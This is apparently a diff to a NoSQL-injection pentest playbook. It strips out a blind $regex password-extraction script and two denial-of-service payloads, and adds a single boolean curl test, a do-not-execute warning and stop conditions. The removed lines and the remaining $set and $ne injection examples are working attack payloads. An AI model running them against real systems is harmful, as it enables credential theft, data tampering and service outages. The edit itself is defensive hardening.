@@ -66,22 +66,14 @@ nuclei -u http://<target> -t vulnerabilities/nosql-injection/
 
 ## Exploitation
 
-### Blind Extract Data via $regex
+### Blind Detection via `$regex` (single-character oracle only — no bulk extraction)
 
-```python
-import requests
-import string
+Test one boolean match through `violin_exec` (never use unguarded `requests.post` scripts or extract full passwords):
 
-chars = string.ascii_lowercase + string.digits
-password = ""
-for i in range(40):
-    for c in chars:
-        payload = {"email": "user@example.com", "password": {"$regex": f"^{password}{c}.*"}}
-        r = requests.post("http://<target>/rest/user/login", json=payload)
-        if '"authentication"' in r.text:
-            password += c
-            print(f"Found: {password}")
-            break
+```bash
+curl -sS -i -X POST https://<target>/api/login \
+  -H "Content-Type: application/json" \
+  -d '{"username":"testuser","password":{"$regex":"^a"}}'
 ```
 
 ### $ne (Not Equal) Injection
@@ -128,21 +120,9 @@ curl -X PATCH https://target.com/api/reviews/1 \
   -d '{"$set": {"editorial": "HACKED"}}'
 ```
 
-### NoSQL DoS via $where
+### Availability Hazards (Do NOT Execute)
 
-```bash
-curl -X POST https://target.com/rest/user/login \
-  -H "Content-Type: application/json" \
-  -d '{"email":"admin@test.com","$where":"function(){while(true){}}()"}'
-```
-
-### NoSQL DoS via Recursive Regex
-
-```bash
-curl -X POST https://target.com/rest/user/login \
-  -H "Content-Type: application/json" \
-  -d '{"email":{"$regex":"^(a+)+"},"password":"aaaaaaaaaaaa!"}'
-```
+Do **not** send infinite-loop `$where` functions or catastrophic-backtracking `$regex` payloads against live targets — flag risky operator acceptance statically or from a single benign boolean response.
 
 ## Stop Conditions
 - Generic baseline — see `references/shared-safety.md` §Generic Stop Conditions (pause on unexpected behavior, scope breach, or WAF/IDS trip).
